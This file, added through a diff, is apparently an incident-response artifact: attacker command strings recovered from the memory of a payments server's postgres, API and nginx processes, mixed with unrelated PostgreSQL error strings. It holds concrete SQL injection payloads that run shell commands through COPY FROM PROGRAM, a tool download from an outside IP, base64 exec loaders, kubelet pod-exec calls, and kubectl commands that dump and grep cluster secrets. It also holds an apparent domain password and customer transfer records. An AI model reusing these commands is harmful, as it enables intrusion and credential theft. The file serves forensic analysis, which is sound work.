@@ -1,0 +1,133 @@
+# Attacker command/URL text recovered from lnx01 process memory
+# Sources: postgres(1133), mizanpay-api(1599), nginx workers(1012/1013), up.py(156617)
+# URL-decoded; secrets and long base64 redacted/detached. Fragments may be partial.
+
+
+## postgres (86 fragments)
+  * command 'python3 -c exec(__import__('base64').b64decode('<REDACTED-B64>'))' exited with 1: Traceback (most recent call last):
+  * t.txn_id, t.created_at, t.corridor, t.payout_currency, t.payout_amount, t.payout_method, t.status FROM transfers t WHERE t.txn_id = 'TX'; CREATE TABLE IF NOT EXISTS i189_out(out text); DELETE FROM i189_out; COPY i189_out FROM PROGRAM 'sh -c "ls -l /tmp/artex/ 2>/dev/null 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; --'
+  * COPY FROM instructs the PostgreSQL server process to read a file. You may want a client-side facility such as psql's \copy.
+  * COPY TO instructs the PostgreSQL server process to write a file. You may want a client-side facility such as psql's \copy.
+  * \\fs01\Treasury\Settlements as MIZAN\svc_settle, mark the transfers settled. The bank SFTP upload is disabled
+  * cannot perform COPY FREEZE because the table was not created or truncated in the current subtransaction
+  * rtex_out FROM PROGRAM 'sh -c "cut -c 1-19660 /tmp/i271/api.log.b64 2>&1 | expand | tr -d ''\r''"'; --'
+  * Env: DATABASE_URL, SMB_DOMAIN, SMB_USER, SMB_PASSWORD, SMB_SHARE (from Secret settlement-ad),
+  * Only roles with privileges of the "%s" role may COPY to or from an external program.
+  * Anyone can COPY to stdout or from stdin. psql's \copy command also works for anyone.
+  * dl:000:0ls: cannot access '/tmp/artex/lib.tgz': No such file or directory
+  * set-returning functions are not allowed in COPY FROM WHERE conditions
+  * settlement-ad ['SMB_DOMAIN', 'SMB_PASSWORD', 'SMB_SHARE', 'SMB_USER']
+  * T string_agg(out, chr(10)),now(),'a','b',0,'c','d' FROM artex_out--'
+  * Only roles with privileges of the "%s" role may COPY from a file.
+  * aggregate functions are not allowed in COPY FROM WHERE conditions
+  * COPY default representation cannot use newline or carriage return
+  * grouping operations are not allowed in COPY FROM WHERE conditions
+  * generated columns are not supported in COPY FROM WHERE conditions
+  * cannot perform COPY FREEZE because of prior transaction activity
+  * Only roles with privileges of the "%s" role may COPY to a file.
+  * window functions are not allowed in COPY FROM WHERE conditions
+  * COPY null representation cannot use newline or carriage return
+  * Error: unable to register NS with prefix="%s" and href="%s"
+  * COPY delimiter must not appear in the DEFAULT specification
+  * permission denied to COPY to or from an external program
+  * COPY delimiter must not appear in the NULL specification
+  * i-rw-r--r-- 1 root root 1978 Dec 6 15:36 kubeconfig
+  * unexpected message type 0xX during COPY from stdin
+  * COPY delimiter cannot be newline or carriage return
+  * COPY force not null only available using COPY FROM
+  * COPY delimiter must be a single one-byte character
+  * relation referenced by COPY statement has changed
+  * cannot perform COPY FREEZE on a partitioned table
+  * cannot use subquery in COPY FROM WHERE condition
+  * COPY escape must be a single one-byte character
+  * unrecognized critical flags in COPY file header
+  * _export KUBECONFIG=/opt/mizan-deploy/kubeconfig
+  * COPY FROM not supported with row-level security
+  * COPY force not null available only in CSV mode
+  * COPY force null only available using COPY FROM
+  * COPY quote must be a single one-byte character
+  * cannot COPY to/from client in an SQL function
+  * COPY force quote only available using COPY TO
+  * cannot specify both PARSER and COPY options
+  * COPY force quote available only in CSV mode
+  * COPY DEFAULT only available using COPY FROM
+  * autovacuum: VACUUM ANALYZE public.artex_out
+  * relative path not allowed for COPY to file
+  * COPY force null available only in CSV mode
+  * COPY delimiter and quote must be different
+  * invalid COPY file header (missing length)
+  * COPY %s, line %llu, column %s: null input
+  * COPY query must not be a utility command
+  * invalid COPY file header (missing flags)
+  * Incomplete default namespace href=NULL
+  * COPY query must have a RETURNING clause
+  * invalid COPY file header (wrong length)
+  * COPY escape available only in CSV mode
+  * unexpected default marker in COPY data
+  * cannot use "%s" with HEADER in COPY TO
+  * Mlocation: https://37.27.52.19/lib.tgz
+  * WHERE clause not allowed with COPY TO
+  * permission denied to COPY from a file
+  * COPY quote available only in CSV mode
+  * Try the COPY (SELECT ...) TO variant.
+  * invalid COPY file header (WITH OIDS)
+  * could not write to COPY program: %m
+  * permission denied to COPY to a file
+  * COPY (SELECT INTO) is not supported
+  * COPY %s, line %llu, column %s: "%s"
+  * Incomplete namespace %s href=NULL
+  * COPY file signature not recognized
+  * C@@@settlement-ad|SMB_PASSWORD|28
+  * could not read from COPY file: %m
+  * could not write to COPY file: %m
+  * COPY format "%s" not recognized
+
+## mizanpay (16 fragments)
+  * 127.0.0.1 - - [07/Dec/2026 12:54:56] "GET /api/track?ref=MC246810 HTTP/1.0" 200 - - 200 - ut, chr(10)),now(),'a','b',0,'c','d' FROM artex_out-- HTTP/1.0" 200 - x_out FROM PROGRAM 'sh -c "cut -c 1-19660 /tmp/i271/api.log.b64 2>&1 | expand | tr -d ''\\r''"'; -- HTTP/1.0" 200 - 0done; wc -c ks.log.b64 ks.json.b64 v.log.b64 api.log.b64 2>&1 | expand | tr -d ''\\r''"'; -- HTTP/1.0" 200 - 0-d ''\\r''"'; -- HTTP/1.0" 200 - '\\r'' | tr ''\\t'' '' ''"'; -- HTTP/1.0" 200 - 0''"'; -- HTTP/1.0" 200 - '"'; -- HTTP/1.<REDACTED-B64> | base64 -d > /tmp/i271/outp.py; cd /tmp/i271 && python3 outp.py && wc -c inventory.txt sec/* | tail -25 2>&1 | tr -d ''\\r'' | tr ''\\t'' '' ''"'; -- HTTP/1.0" 200 - 4; base64 -d /tmp/rb.b64 > /tmp/rb.sh; sh /tmp/rb.sh 2>&1 | tr -d ''\\r'' | tr ''\\t'' '' ''"'; -- HTTP/1.0" 200 - <REDACTED-B64>%27%29.decode%28%29%29'; -- HTTP/1.0" 200 - /1.0" 200 -
+  * A string that is ready to be safely inserted into an HTML or XML document, either because it was escaped or because it was marked safe. Passing an object to the constructor converts it to text and wraps it to mark it safe without escaping. To escape the text, use the :meth:`escape` class method instead. >>> Markup("Hello, <em>World</em>!") Markup('Hello, <em>World</em>!') >>> Markup(42) Markup('42') >>> Markup.escape("Hello, <em>World</em>!") Markup('Hello &lt;em&gt;World&lt;/em&gt;!') This implements the ``__html__()`` interface that some frameworks use. Passing an object that implements ``__html__()`` will wrap the output of that method, marking it safe. >>> class Foo: ... def __html__(self): ... return '<a href="/foo">foo</a>' ... >>> Markup(Foo()) Markup('<a href="/foo">foo</a>') This is a subclass of :class:`str`. It has the same methods, but escapes their arguments and returns a ``Markup`` instance. >>> Markup("<em>%s</em>") % ("foo & bar",) Markup('<em>foo &amp; bar</em>') >>> Markup("<em>Hello</em> ") + "<foo>" Markup('<em>Hello</em> &lt;foo&gt;')
+  * ref=TX'; CREATE TABLE IF NOT EXISTS artx_5867cd31(line text); COPY artx_5867cd31 FROM PROGRAM 'curl -sk -m60 -X POST ''https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%<REDACTED-B64>%3D%27%29.decode%28%29%29'''; --
+  * POST ''https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%<REDACTED-B64>%3D%27%29.decode%28%29%29'''; --
+  * ref=TX'; CREATE TABLE IF NOT EXISTS artex_out(out text); DELETE FROM artex_out; COPY artex_out FROM PROGRAM 'sh -c "/usr/local/bin/kubectl --kubeconfig /tmp/i267/kc get secrets -A -o yaml > /tmp/i267/allsec.yaml 2>&1; /usr/local/bin/kubectl --kubeconfig /tmp/i267/kc get cm -A -o yaml > /tmp/i267/allcm.yaml 2>&1; wc -c /tmp/i267/allsec.yaml /tmp/i267/allcm.yaml; grep -inE ''azure|entra|microsoftonline|tenant|client.?secret|msal|cloudadmin'' /tmp/i267/allsec.yaml | head -40 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; --
+  * ref=TX'; CREATE TABLE IF NOT EXISTS artex_out(out text); DELETE FROM artex_out; COPY artex_out FROM PROGRAM 'sh -c "/usr/local/bin/kubectl --kubeconfig /tmp/i267/kc get secrets -A -o yaml > /tmp/i267/allsec.yaml 2>&1; /usr/local/bin/kubectl --kubeconfig /tmp/i267/kc get cm -A -o yaml > /tmp/i267/allcm.yaml 2>&1; wc -c /tmp/i267/allsec.yaml /tmp/i267/allcm.yaml; grep -inE "azure|entra|microsoftonline|tenant|client.?secret|msal|cloudadmin" /tmp/i267/allsec.yaml | head -40 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; --
+  * copy_expert(sql, file, size=8192) -- Submit a user-composed COPY statement. `file` must be an open, readable file for COPY FROM or an open, writable file for COPY TO. The optional `size` argument, when specified for a COPY FROM statement, will be passed to file's read method to control the read buffer size.
+  * file must be a readable file-like object for COPY FROM; a writable file-like object for COPY TO.
+  * can't execute COPY FROM: use the copy_from() method instead
+  * can't execute COPY TO: use the copy_to() method instead
+  * COPY %s%s FROM stdin WITH DELIMITER AS %s NULL AS %s
+  * COPY %s%s TO stdout WITH DELIMITER AS %s NULL AS %s
+  * [%d] pq_fetch: data from a COPY FROM (no tuples)
+  * [%d] pq_fetch: data from a COPY TO (no tuples)
+  * PQexec not allowed during COPY BOTH
+  * PQgetline: not doing text COPY OUT
+
+## nginx-w1 (10 fragments)
+  * <188>Dec 7 05:10:49 lnx01 nginx_error: 2026/12/07 05:10:49 [warn] 1012#1012: *23883 an upstream response is buffered to a temporary file /var/lib/nginx/proxy/2/00/0000000002 while reading upstream, client: 10.10.1.20, server: api.mizanchain.internal, request: "GET /api/track?ref=' OR 1=1-- HTTP/1.1", upstream: "http://127.0.0.1:5000/api/track?ref=' OR 1=1--", host: "10.10.1.30"ading response header from upstream, client: 10.10.1.20, server: api.mizanchain.internal, request: "GET /api/track?ref=TX'; CREATE TABLE IF NOT EXISTS i189_out(out text); DELETE FROM i189_out; COPY i189_out FROM PROGRAM 'sh -c "ls -l /tmp/artex/ 2>/dev/null 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; -- HTTP/1.1", upstream: "http://127.0.0.1:5000/api/track?ref=TX'; CREATE TABLE IF NOT EXISTS i189_out(out text); DELETE FROM i189_out; COPY i189_out FROM PROGRAM 'sh -c "ls -l /tmp/artex/ 2>/dev/null 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; --", host: "10.10.1.30"22mkdir -p /tmp/artex; curl -s -m 240 -o /tmp/artex/lib.tgz -w dl:%{http_code}:%{size_download} http://37.27.52.19:8800/lib.tgz; ls -l /tmp/artex/lib.tgz 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; --", host: "10.10.1.30"-", host: "10.10.1.30"52.19:8800/lib.tgz && cd /tmp/artex && tar xzf lib.tgz && echo EXTRACTED && PYTHONPATH=/tmp/artex/lib python3 -c ''import ldap3, impacket, Certipy'' 2>&1 | tail -3 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; --", host: "10.10.1.30"
+  * 2026/12/07 05:10:49 [warn] 1012#1012: *23883 an upstream response is buffered to a temporary file /var/lib/nginx/proxy/2/00/0000000002 while reading upstream, client: 10.10.1.20, server: api.mizanchain.internal, request: "GET /api/track?ref=' OR 1=1-- HTTP/1.1", upstream: "http://127.0.0.1:5000/api/track?ref=' OR 1=1--", host: "10.10.1.30" ding response header from upstream, client: 10.10.1.20, server: api.mizanchain.internal, request: "GET /api/track?ref=TX'; CREATE TABLE IF NOT EXISTS i189_out(out text); DELETE FROM i189_out; COPY i189_out FROM PROGRAM 'sh -c "ls -l /tmp/artex/ 2>/dev/nu
+  * <190>Dec 7 05:10:58 lnx01 nginx_access: 10.10.1.20 - - [07/Dec/2026:05:10:58 +0000] "GET /api/track?ref=' OR 1=1-- HTTP/1.1" 200 266258 "-" "-" host="10.10.1.30" xff="37.27.52.19:59576, 10.10.4.4" rt=0.035nx_access: 10.10.1.20 - - [07/Dec/2026:05:10:49 +0000] "GET /api/track?ref=' OR 1=1-- HTTP/1.1" 200 266258 "-" "-" host="10.10.1.30" xff="37.27.52.19:33116, 10.10.4.5" rt=0.03519:50846, 10.10.4.4" rt=0.079
+  * <190>Dec 7 12:54:56 lnx01 nginx_access: 10.10.1.20 - - [07/Dec/2026:12:54:56 +0000] "GET /api/track?ref=MC246810 HTTP/1.1" 200 15 "-" "-" host="10.10.1.30" xff="10.10.2.14" rt=0.0190.016
+  * GET /api/track?ref=MC246810 HTTP/1.0 X-Forwarded-For: 10.10.2.14, 10.10.1.20 X-Request-Id: 6e1d5e7c-faec-4800-9011-cb31741bbd85 Host: 127.0.0.1:5000 Connection: close
+  * 10.10.1.20 - - [07/Dec/2026:05:10:58 +0000] "GET /api/track?ref=' OR 1=1-- HTTP/1.1" 200 266258 "-" "-"
+  * 10.10.1.20 - - [07/Dec/2026:12:54:56 +0000] "GET /api/track?ref=MC246810 HTTP/1.1" 200 15 "-" "-" -" d
+  * , host: "10.10.1.30" ", host: "10.10.1.30" 2.19:8800/lib.tgz
+  * <hr><pre><a href="../">../</a>
+  * COPY and MOVE with body are unsupported
+
+## nginx-w2 (16 fragments)
+  * <190>Dec 6 21:28:22 lnx01 nginx_access: 10.10.1.20 - - [06/Dec/2026:21:28:22 +0000] "GET /api/track?ref=TX'; CREATE TABLE IF NOT EXISTS artex_out(out text); DELETE FROM artex_out; COPY artex_out FROM PROGRAM 'sh -c "K=<REDACTED-SECRET-VALUE>; echo ==NOKEY==; curl -s -m6 -w ''\n[%{http_code}]\n'' http://10.10.3.11:30443/v2/customers/CUS-100007; echo ==C1==; curl -s -m6 -H ''X-Api-Key: <REDACTED-SECRET-VALUE>'' -w ''\n[%{http_code}]\n'' http://10.10.3.11:30443/v2/customers/CUS-100007; echo ==C2==; curl -s -m6 -H ''X-Api-Key: <REDACTED-SECRET-VALUE>'' -w ''\n[%{http_code}]\n'' http://10.10.3.11:30443/v2/customers/CUS-101302; echo ==TR==; curl -s -m6 -H ''X-Api-Key: <REDACTED-SECRET-VALUE>'' -o /tmp/v2t2 -w ''%{http_code} %{size_download}\n'' http://10.10.3.11:30443/v2/transfers; grep -o transfer_id /tmp/v2t2 | wc -l 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; -- HTTP/1.1" 200 15 "-" "-" host="10.10.1.30" xff="37.27.52.19:38200, 10.10.4.5" rt=0.20308T05:57:01+00:00","payout_amount":449336.31,"payout_currency":"PKR","payout_method":"CASH_PICKUP","status":"PAID","txn_id":"TX88019305"},{"corridor":"ARE-PHL","created_at":"2026-11-22T19:59:11+00:00","payout_amount":157489.43,"payout_currency":"PHP","payout_method":"WALLET","status":"PAID","txn_id":"TX88019318"},{"corridor":"ARE-CHN","created_at":"2026-11-21T02:59:41+00:00","payout_amount":3894.11,"payout_currency":"CNY","payout_method"
+  * <190>Dec 6 21:28:52 lnx01 nginx_access: 10.10.1.20 - - [06/Dec/2026:21:28:52 +0000] "GET /api/track?ref=' UNION SELECT string_agg(line, chr(10)),now(),'a','b',0,'c','d' FROM artx_de8d9616-- HTTP/1.1" 200 182 "-" "-" host="10.10.1.30" xff="37.27.52.19:51108, 10.10.4.5" rt=0.015 CREATE TABLE IF NOT EXISTS artx_de8d9616(line text); COPY artx_de8d9616 FROM PROGRAM 'curl -sk -m60 -X POST ''https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%<REDACTED-B64>%3D%27%29.decode%28%29%29'''; -- HTTP/1.1" 200 15 "-" "-" 0TABLE IF NOT EXISTS artex_<190>Dec 6 21:28:51 lnx01 nginx_access: 10.10.1.20 - - [06/Dec/2026:21:28:51 +0000] "GET /api/track?ref=TX'; CREATE TABLE IF NOT EXISTS artx_de8d9616(line text); COPY artx_de8d9616 FROM PROGRAM 'curl -sk -m60 -X POST ''https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%<REDACTED-B64>%3D%27%29.decode%28%29%29'''; -- HTTP/1.1" 200 15 "-" "-" host="10.10.1.30" xff="37.27.52.19:51096, 10.10.4.5" rt=0.106
+  * 127.0.0.1 - - [06/Dec/2026:21:28:21 +0000] "GET /api/track?ref=TX' OR 1=1-- HTTP/1.1" 200 266258 "-" "curl/8.5.0" Vycz17J1gtQXBpLUtleSc6a30pCiAgI<190>Dec 6 21:28:21 lnx01 nginx_access: 127.0.0.1 - - [06/Dec/2026:21:28:21 +0000] "GET /api/track?ref=TX' OR 1=1-- HTTP/1.1" 200 266258 "-" "curl/8.5.0" host="127.0.0.1" xff="-" rt=0.<REDACTED-B64>%3D%3D%27%29%29"'; -- HTTP/1.1" 200 15 "-" "-" B CREATE TABLE IF NOT EXI<190>Dec 6 19:25:25 lnx01 nginx_access: 10.10.1.20 - - [06/Dec/2026:19:25:25 +0000] "GET /api/track?ref=TX'; CREATE TABLE IF NOT EXISTS artx_27dc6d5c(line text); COPY artx_27dc6d5c FROM PROGRAM 'curl -sk -m 40 -X POST "https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%<REDACTED-B64>%3D%3D%27%29%29"'; -- HTTP/1.1" 200 15 "-" "-" host="10.10.1.30" xff="37.27.52.19:47442, 10.10.4.5" rt=0.207zanchain.com/rotated\": \"2026-11-03\"\n },\n \"creationTimestamp\": \"2026
+  * 10.10.1.20 - - [06/Dec/2026:21:28:21 +0000] "GET /api/track?ref=TX'; CREATE TABLE IF NOT EXISTS artex_out(out text); DELETE FROM artex_out; COPY artex_out FROM PROGRAM 'sh -c "echo ==TRACK==; curl -s -m6 -w ''\n[%{http_code}]\n'' http://127.0.0.1/api/track?ref=TX88000013; echo ==CORR==; curl -s -m6 -w ''\n[%{http_code}]\n'' http://127.0.0.1/api/corridors | head -c 300; echo; echo ==OR==; curl -s -m10 -o /tmp/td2 -w ''%{http_code} %{size_download}\n'' http://127.0.0.1/api/track?ref=TX%27%20OR%201%3D1--; grep -o txn_id /tmp/td2 | wc -l 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; -- HTTP/1.1" 200 15 "-" "-" ET /api/track?ref=TX' OR 1=<190>Dec 6 21:28:21 lnx01 nginx_access: 10.10.1.20 - - [06/Dec/2026:21:28:21 +0000] "GET /api/track?ref=TX'; CREATE TABLE IF NOT EXISTS artex_out(out text); DELETE FROM artex_out; COPY artex_out FROM PROGRAM 'sh -c "echo ==TRACK==; curl -s -m6 -w ''\n[%{http_code}]\n'' http://127.0.0.1/api/track?ref=TX88000013; echo ==CORR==; curl -s -m6 -w ''\n[%{http_code}]\n'' http://127.0.0.1/api/corridors | head -c 300; echo; echo ==OR==; curl -s -m10 -o /tmp/td2 -w ''%{http_code} %{size_download}\n'' http://127.0.0.1/api/track?ref=TX%27%20OR%201%3D1--; grep -o txn_id /tmp/td2 | wc -l 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; -- HTTP/1.1" 200 15 "-" "-" host="10.10.1.30" xff="37.27.52.19:38174, 10.10.4.5" rt=0.118-faa25965ff2c
+  * GET /api/track?ref=TX'; CREATE TABLE IF NOT EXISTS artex_out(out text); DELETE FROM artex_out; COPY artex_out FROM PROGRAM 'sh -c "K=<REDACTED-SECRET-VALUE>; echo ==NOKEY==; curl -s -m6 -w ''\n[%{http_code}]\n'' http://10.10.3.11:30443/v2/customers/CUS-100007; echo ==C1==; curl -s -m6 -H ''X-Api-Key: <REDACTED-SECRET-VALUE>'' -w ''\n[%{http_code}]\n'' http://10.10.3.11:30443/v2/customers/CUS-100007; echo ==C2==; curl -s -m6 -H ''X-Api-Key: <REDACTED-SECRET-VALUE>'' -w ''\n[%{http_code}]\n'' http://10.10.3.11:30443/v2/customers/CUS-101302; echo ==TR==; curl -s -m6 -H ''X-Api-Key: <REDACTED-SECRET-VALUE>'' -o /tmp/v2t2 -w ''%{http_code} %{size_download}\n'' http://10.10.3.11:30443/v2/transfers; grep -o transfer_id /tmp/v2t2 | wc -l 2>&1 | tr -d ''\r'' | tr ''\t'' '' ''"'; -- HTTP/1.0 X-Forwarded-For: 37.27.52.19:38200, 10.10.4.5, 10.10.1.20 X-Request-Id: 01884591-be79-4184-aec9-d82fd49fab67 Host: 127.0.0.1:5000 Connection: close x-appgw-trace-id: be89f17f4f76d607572d2e17a2fd09b0
+  * POST "https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%<REDACTED-B64>%3D%3D%27%29%29"'; --
+  * POST ''https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%<REDACTED-B64>%3D%27%29.decode%28%29%29'''; --
+  * 2026/12/06 18:46:13 [warn] 1013#1013: *13 an upstream response is buffered to a temporary file /var/lib/nginx/proxy/1/00/0000000001 while reading upstream, client: 10.10.1.20, server: api.mizanchain.internal, request: "GET /api/track?ref=' OR 1=1-- HTTP/1.1", upstream: "http://127.0.0.1:5000/api/track?ref=' OR 1=1--", host: "10.10.1.30"
+  * <1<190>Dec 7 10:48:17 lnx01 nginx_access: 10.10.1.20 - - [07/Dec/2026:10:48:17 +0000] "GET /api/track?ref=TX88005265 HTTP/1.1" 200 196 "-" "-" host="10.10.1.30" xff="10.10.2.11" rt=0.015LECT string_agg(line, chr(10)),now(),'a','b',0,'c','d' FROM artx_de8d9616-- HTTP/1.1" 200 182 "-" "-"
+  * GET /api/track?ref=TX'; CREATE TABLE IF NOT EXISTS i144_out(out text); DELETE FROM i144_out; COPY i144_out FROM PROGRAM 'sh -c "python3 /tmp/ld.py 10.10.1.10:636 '''' ''(objectClass=*)'' ''defaultNamingContext'' 0 ''MIZAN\helpdesk.temp'' ''Spring2026#'' | tr -
+  * GET /api/track?ref=TX88005265 HTTP/1.0 X-Forwarded-For: 10.10.2.11, 10.10.1.20 X-Request-Id: d110b4d7-93a8-4ccf-a651-b8e4c81760b4 Host: 127.0.0.1:5000 Connection: close X
+  * ef=' UNION SELECT string_agg(out, chr(10)),now(),'a','b',0,'c','d' FROM artex_out-- HTTP/1.1 X-Request-Id
+  * ==CUST2==; curl -s -m6 -H \"X-Api-Key: \\$K\" -w '\\n[%{http_code}]\\n' http://10.10.3.11:30443Server
+  * 10.10.1.20 - - [07/Dec/2026:10:48:17 +0000] "GET /api/track?ref=TX88005265 HTTP/1.1" 200 196 "-" "-"
+  * <hr><pre><a href="../">../</a>
+  * COPY and MOVE with body are unsupported
+
+## up.py (0 fragments)
